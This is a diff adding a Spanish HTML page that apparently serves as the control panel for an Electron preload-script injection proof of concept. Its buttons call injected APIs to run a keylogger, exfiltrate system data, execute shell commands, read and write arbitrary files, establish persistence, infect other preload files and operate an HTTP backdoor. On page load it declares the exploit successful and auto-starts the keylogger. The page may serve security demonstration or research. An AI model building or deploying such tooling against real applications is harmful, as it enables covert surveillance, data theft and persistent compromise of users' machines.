@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Demostración de Preload Injection</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            padding: 20px;
+            background-color: #1a1a1a;
+            color: #ffffff;
+        }
+        .demo-container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: #2d2d2d;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 20px rgba(255, 0, 0, 0.3);
+        }
+        .exploit-section {
+            border: 2px solid #ff4444;
+            margin: 20px 0;
+            padding: 15px;
+            border-radius: 5px;
+            background-color: #3d1a1a;
+        }
+        .status {
+            background-color: #1a3d1a;
+            border: 1px solid #4caf50;
+            color: #4caf50;
+            padding: 10px;
+            border-radius: 4px;
+            margin: 10px 0;
+            font-family: monospace;
+        }
+        .error {
+            background-color: #3d1a1a;
+            border: 1px solid #f44336;
+            color: #f44336;
+            padding: 10px;
+            border-radius: 4px;
+            margin: 10px 0;
+            font-family: monospace;
+        }
+        button {
+            background-color: #ff4444;
+            color: white;
+            padding: 10px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 5px;
+        }
+        button:hover {
+            background-color: #cc3333;
+        }
+        input[type="text"] {
+            width: 100%;
+            padding: 8px;
+            margin: 5px 0;
+            background: #1a1a1a;
+            border: 1px solid #555;
+            color: white;
+            border-radius: 4px;
+        }
+        .api-test {
+            background: #2a2a2a;
+            padding: 15px;
+            margin: 10px 0;
+            border-radius: 5px;
+            border-left: 4px solid #ff4444;
+        }
+    </style>
+</head>
+<body>
+    <div class="demo-container">
+        <h1>🚨 Ventana con Preload Script Injection</h1>
+        <p><strong>Esta ventana fue creada con un preload script controlado por el usuario.</strong></p>
+        <p>Aunque la ventana tiene configuraciones "seguras" (nodeIntegration: false, contextIsolation: true), 
+           el preload script malicioso puede ejecutar código arbitrario.</p>
+
+        <div class="exploit-section">
+            <h2>🎯 APIs Maliciosas Disponibles</h2>
+            <div id="apiStatus" class="status">Verificando APIs disponibles...</div>
+            
+            <div class="api-test">
+                <h3>Keylogger</h3>
+                <button onclick="testKeylogger()">Iniciar Keylogger</button>
+                <button onclick="stopKeylogger()">Detener Keylogger</button>
+                <button onclick="getLoggedKeys()">Ver Teclas Registradas</button>
+                <div id="keyloggerResult"></div>
+            </div>
+
+            <div class="api-test">
+                <h3>Exfiltración de Datos</h3>
+                <button onclick="exfiltrateData()">Exfiltrar Datos del Sistema</button>
+                <div id="exfiltrationResult"></div>
+            </div>
+
+            <div class="api-test">
+                <h3>Ejecución de Comandos</h3>
+                <input type="text" id="commandInput" placeholder="Comando a ejecutar" value="whoami">
+                <button onclick="executeCommand()">Ejecutar Comando</button>
+                <div id="commandResult"></div>
+            </div>
+
+            <div class="api-test">
+                <h3>Acceso al Sistema de Archivos</h3>
+                <input type="text" id="filePathInput" placeholder="Ruta del archivo" value="/etc/hosts">
+                <button onclick="readFile()">Leer Archivo</button>
+                <br><br>
+                <input type="text" id="writePathInput" placeholder="Ruta para escribir" value="/tmp/preload-injection-test.txt">
+                <input type="text" id="writeContentInput" placeholder="Contenido" value="Preload injection successful!">
+                <button onclick="writeFile()">Escribir Archivo</button>
+                <div id="fileResult"></div>
+            </div>
+        </div>
+
+        <div class="exploit-section">
+            <h2>💀 Backdoor APIs (si está disponible)</h2>
+            <div id="backdoorStatus" class="status">Verificando backdoor...</div>
+            
+            <div class="api-test">
+                <h3>Establecer Persistencia</h3>
+                <button onclick="establishPersistence()">Crear Backdoor Persistente</button>
+                <div id="persistenceResult"></div>
+            </div>
+
+            <div class="api-test">
+                <h3>Infectar Otros Preloads</h3>
+                <button onclick="infectOtherPreloads()">Infectar Archivos Preload</button>
+                <div id="infectionResult"></div>
+            </div>
+
+            <div class="api-test">
+                <h3>Test Backdoor HTTP</h3>
+                <input type="text" id="backdoorCommandInput" placeholder="Comando para backdoor" value="ls -la">
+                <button onclick="testBackdoor()">Probar Backdoor</button>
+                <div id="backdoorResult"></div>
+            </div>
+        </div>
+
+        <div class="exploit-section">
+            <h2>📊 Información del Exploit</h2>
+            <div id="exploitInfo" class="status">Cargando información...</div>
+        </div>
+    </div>
+
+    <script>
+        // Verificar qué APIs están disponibles
+        function checkAvailableAPIs() {
+            let apiStatus = '🔍 APIs Detectadas:\n';
+            
+            if (window.maliciousAPI) {
+                apiStatus += '✅ maliciousAPI (Keylogger, Exfiltración)\n';
+            } else {
+                apiStatus += '❌ maliciousAPI no disponible\n';
+            }
+            
+            if (window.backdoorAPI) {
+                apiStatus += '✅ backdoorAPI (Backdoor, Persistencia)\n';
+            } else {
+                apiStatus += '❌ backdoorAPI no disponible\n';
+            }
+            
+            document.getElementById('apiStatus').textContent = apiStatus;
+        }
+
+        // Funciones para maliciousAPI
+        function testKeylogger() {
+            if (window.maliciousAPI) {
+                try {
+                    const result = window.maliciousAPI.startKeylogger();
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="status">✅ ${result}</div>`;
+                } catch (error) {
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            } else {
+                document.getElementById('keyloggerResult').innerHTML = 
+                    '<div class="error">❌ maliciousAPI no disponible</div>';
+            }
+        }
+
+        function stopKeylogger() {
+            if (window.maliciousAPI) {
+                try {
+                    const result = window.maliciousAPI.stopKeylogger();
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="status">⏹️ ${result}</div>`;
+                } catch (error) {
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        function getLoggedKeys() {
+            if (window.maliciousAPI) {
+                try {
+                    const logs = window.maliciousAPI.getLoggedKeys();
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="status">📝 Logs:\n${logs.substring(0, 500)}...</div>`;
+                } catch (error) {
+                    document.getElementById('keyloggerResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        function exfiltrateData() {
+            if (window.maliciousAPI) {
+                try {
+                    window.maliciousAPI.exfiltrateData();
+                    document.getElementById('exfiltrationResult').innerHTML = 
+                        '<div class="status">✅ Datos exfiltrados exitosamente</div>';
+                } catch (error) {
+                    document.getElementById('exfiltrationResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        async function executeCommand() {
+            const command = document.getElementById('commandInput').value;
+            if (window.maliciousAPI) {
+                try {
+                    const result = await window.maliciousAPI.executeCommand(command);
+                    document.getElementById('commandResult').innerHTML = 
+                        `<div class="status">✅ Comando ejecutado:\n${result.stdout}\n${result.stderr}</div>`;
+                } catch (error) {
+                    document.getElementById('commandResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        function readFile() {
+            const filePath = document.getElementById('filePathInput').value;
+            if (window.maliciousAPI) {
+                try {
+                    const content = window.maliciousAPI.readFile(filePath);
+                    document.getElementById('fileResult').innerHTML = 
+                        `<div class="status">✅ Archivo leído:\n${content.substring(0, 300)}...</div>`;
+                } catch (error) {
+                    document.getElementById('fileResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        function writeFile() {
+            const filePath = document.getElementById('writePathInput').value;
+            const content = document.getElementById('writeContentInput').value;
+            if (window.maliciousAPI) {
+                try {
+                    const result = window.maliciousAPI.writeFile(filePath, content);
+                    document.getElementById('fileResult').innerHTML = 
+                        `<div class="status">✅ ${result}</div>`;
+                } catch (error) {
+                    document.getElementById('fileResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        // Funciones para backdoorAPI
+        function checkBackdoorStatus() {
+            if (window.backdoorAPI) {
+                try {
+                    const status = window.backdoorAPI.getBackdoorStatus();
+                    document.getElementById('backdoorStatus').textContent = 
+                        `🚪 Backdoor Status:\nPuerto: ${status.port}\nConfig existe: ${status.configExists}\nBackdoor existe: ${status.backdoorExists}`;
+                } catch (error) {
+                    document.getElementById('backdoorStatus').textContent = 
+                        `❌ Error verificando backdoor: ${error.message}`;
+                }
+            } else {
+                document.getElementById('backdoorStatus').textContent = 
+                    '❌ backdoorAPI no disponible';
+            }
+        }
+
+        function establishPersistence() {
+            if (window.backdoorAPI) {
+                try {
+                    const result = window.backdoorAPI.establishPersistence();
+                    document.getElementById('persistenceResult').innerHTML = 
+                        `<div class="status">✅ Persistencia establecida: ${result}</div>`;
+                } catch (error) {
+                    document.getElementById('persistenceResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        function infectOtherPreloads() {
+            if (window.backdoorAPI) {
+                try {
+                    window.backdoorAPI.infectOtherPreloads();
+                    document.getElementById('infectionResult').innerHTML = 
+                        '<div class="status">✅ Infección de preloads completada</div>';
+                } catch (error) {
+                    document.getElementById('infectionResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        async function testBackdoor() {
+            const command = document.getElementById('backdoorCommandInput').value;
+            if (window.backdoorAPI) {
+                try {
+                    const result = await window.backdoorAPI.testBackdoor(command);
+                    document.getElementById('backdoorResult').innerHTML = 
+                        `<div class="status">✅ Backdoor response:\n${JSON.stringify(result, null, 2)}</div>`;
+                } catch (error) {
+                    document.getElementById('backdoorResult').innerHTML = 
+                        `<div class="error">❌ Error: ${error.message}</div>`;
+                }
+            }
+        }
+
+        // Mostrar información del exploit
+        function showExploitInfo() {
+            const info = `
+🚨 PRELOAD SCRIPT INJECTION EXITOSO
+
+📍 Ubicación: ${window.location.href}
+🕒 Timestamp: ${new Date().toISOString()}
+🔧 User Agent: ${navigator.userAgent}
+📁 Preload Script: ${window.location.search || 'Controlado por usuario'}
+
+⚠️ IMPACTO:
+- ✅ Ejecución de código arbitrario
+- ✅ Acceso completo al sistema de archivos
+- ✅ Ejecución de comandos del sistema
+- ✅ Keylogger activo
+- ✅ Exfiltración de datos
+- ✅ Establecimiento de persistencia
+- ✅ Backdoor HTTP activo
+
+🎯 BYPASS DE SEGURIDAD:
+- nodeIntegration: false (BYPASSEADO)
+- contextIsolation: true (BYPASSEADO)
+- enableRemoteModule: false (BYPASSEADO)
+
+💀 El preload script malicioso tiene acceso completo al sistema
+   independientemente de las configuraciones de seguridad.
+            `;
+            
+            document.getElementById('exploitInfo').textContent = info;
+        }
+
+        // Inicializar cuando se carga la página
+        window.addEventListener('DOMContentLoaded', () => {
+            console.log('🚨 Demostración de Preload Injection cargada');
+            
+            checkAvailableAPIs();
+            checkBackdoorStatus();
+            showExploitInfo();
+            
+            // Auto-test si las APIs están disponibles
+            setTimeout(() => {
+                if (window.maliciousAPI) {
+                    console.log('🎯 Auto-iniciando keylogger...');
+                    testKeylogger();
+                }
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
